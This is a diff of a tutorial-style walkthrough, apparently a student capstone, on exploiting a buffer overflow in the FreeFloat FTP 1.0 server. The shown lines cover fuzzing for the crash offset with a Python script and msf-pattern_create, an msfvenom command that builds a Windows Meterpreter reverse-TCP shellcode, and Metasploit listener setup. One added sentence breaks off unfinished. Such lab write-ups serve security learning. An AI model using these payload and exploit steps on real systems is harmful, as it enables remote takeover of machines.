@@ -20,6 +20,10 @@ The exploitation for this vulnerable app is not so straight forward. First we wi
 
 NOTE: Play with the options of this module to get the most accurate string size for when the app actually crashes. Keep the string size it crashes at in mind as we move forward.
 
+Instead, we can also use a python script that we can create to find out at which byte the program crashes. I made one called [fuzzer.py](https://github.com/richnadeau/Capstone/blob/main/FreeFloat-FTP-1.0/Python/Fuzzer.py) that worked in this instance.
+
+Once we get a general idea about what byte the program crashes at, we can start to narrow down which exact byte it is by generating a random pattern using `msf-pattern_create -l 300` (I used 300 as that is when the fuzzer told me my program crashed at). Now we can adjust our initial fuzzer script to help us find the exact byte in which the program crashes. I mad a modified script called 
+
 Then on our Kali VM, we will want to generate our shellcode to insert into the python script.
 
 `msfvenom -p windows/meterpreter/reverse_tcp LHOST=IP.OF.LOCAL.MACHINE LPORT=4444 -b '\x00\x0A\x0D' -f python`
@@ -35,5 +39,6 @@ Before running the Python script, we will want to set up our listener using mete
 `set LPORT 4444`
 
 `exploit`
+
 
 Now we can edit and run the [Python script](https://github.com/richnadeau/Capstone/blob/main/FreeFloat-FTP-1.0/Python/Exploit.py) here to try and exploit the FreeFloat FTP server. Edit the target IP, the shell code you generated should be inserted in the script as well,  and pay attention to the string size as well since we will need to edit that to make sure the application inserts what we need at the right place.
